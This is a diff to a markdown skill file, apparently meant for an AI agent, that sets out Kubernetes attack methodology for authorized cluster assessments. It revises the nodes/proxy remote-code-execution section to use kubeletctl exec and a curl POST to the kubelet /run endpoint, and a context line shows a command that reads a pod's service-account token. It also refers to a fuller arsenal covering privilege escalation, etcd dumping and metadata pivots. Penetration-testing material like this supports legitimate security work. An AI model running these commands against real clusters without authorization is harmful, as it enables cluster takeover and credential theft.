@@ -1,7 +1,7 @@
 ---
 name: godmode-kubernetes
 description: "Kubernetes attack path methodology for authorized cluster assessments: recon (kubectl auth can-i, kube-hunter), RBAC abuse and privilege escalation (verb/resource combos, escalate/bind, token/secret access, impersonation), service-account token theft and reuse, exposed kubelet (10250) read/exec and the nodes/proxy RCE path, etcd and control-plane exposure, pod-to-node escape, admission-controller / Pod Security bypass, and cloud-metadata (IMDS) pivots from a pod, and ingress-nginx IngressNightmare (CVE-2025-1974) admission-controller RCE. Tooling: kubectl, kube-hunter, peirates, kubeletctl, kdigger, rbac-police. Load when testing a Kubernetes cluster, a stolen kubeconfig/SA token, or a pod you control."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: container
 surface: "Kubernetes cluster (control plane, nodes, workloads)"
@@ -216,13 +216,14 @@ kubeletctl -i --server <node> exec "cat /var/run/secrets/kubernetes.io/serviceac
 
 ### nodes/proxy → RCE (modern, low-privilege path)
 
-Horizon3 (disclosed Jan 2026, Graham Helton) showed that a service account with only `nodes/proxy` **GET** and network reach to the kubelet can execute arbitrary commands in any pod on reachable nodes — including privileged system pods — because the API server proxies the request to the kubelet's exec endpoint. This verb is common on monitoring/metrics SAs, so a seemingly "read-only" token becomes full node-pod RCE.
+Horizon3 (disclosed Jan 2026, Graham Helton) showed that a service account with only `nodes/proxy` **get** and network reach to the kubelet can execute arbitrary commands in any pod on reachable nodes — including privileged system pods. The get-only path uses the kubelet **`/exec`** endpoint, which runs over a **WebSocket upgraded from a GET** (so the `get` verb is enough). The kubelet `/run` endpoint, by contrast, is a **POST** — proxying to it needs `nodes/proxy` **create**. This verb is common on monitoring/metrics SAs, so a seemingly "read-only" token becomes full node-pod RCE.
 
 ```bash
-# With a token that has nodes/proxy get:
-curl -sk -H "Authorization: Bearer $TOKEN" \
-  "$APISERVER/api/v1/nodes/<node>/proxy/run/<ns>/<pod>/<container>?cmd=id"
-# or via kubectl's proxy to the kubelet exec path
+# nodes/proxy get -> /exec WebSocket; kubeletctl drives the upgrade for you:
+kubeletctl -i --server <node> --kubelet-api-server "$APISERVER" exec "id" -p <pod> -c <container> -n <ns>
+# /run via the proxy is POST and needs nodes/proxy CREATE (not get):
+curl -sk -H "Authorization: Bearer $TOKEN" -XPOST \
+  "$APISERVER/api/v1/nodes/<node>/proxy/run/<ns>/<pod>/<container>" -d "cmd=id"
 ```
 
 ### Pod → node escape
@@ -293,7 +294,7 @@ Mitigation to look for (and to recommend if unpatched): the admission webhook di
 
 ## Command Arsenal
 
-The blocks above cover the common path. The **full, copy-paste arsenal** — token/identity harvesting, exhaustive `auth can-i`/rbac-police/kubectl-who-can enumeration, every RBAC privesc primitive with the exact verb/resource and the command that abuses it, the complete kubelet (10250/10255) and `nodes/proxy` RCE set via `kubeletctl` and raw curl, etcd dumping, pod→node escape manifests, IMDS/metadata pivots for AWS/GCP/Azure, Peirates-driven end-to-end chains, and IngressNightmare — is in [`arsenal.md`](arsenal.md). Load it when you need the exhaustive set for a specific identity or exposure.
+The blocks above cover the common path. The **full, copy-paste arsenal** — token/identity harvesting, full `auth can-i`/rbac-police/kubectl-who-can enumeration, every RBAC privesc primitive with the exact verb/resource and the command that abuses it, the complete kubelet (10250/10255) and `nodes/proxy` RCE set via `kubeletctl` and raw curl, etcd dumping, pod→node escape manifests, IMDS/metadata pivots for AWS/GCP/Azure, Peirates-driven end-to-end chains, and IngressNightmare — is in [`arsenal.md`](arsenal.md). Load it when you need the full set for a specific identity or exposure.
 
 Minimum high-signal set:
 ```bash
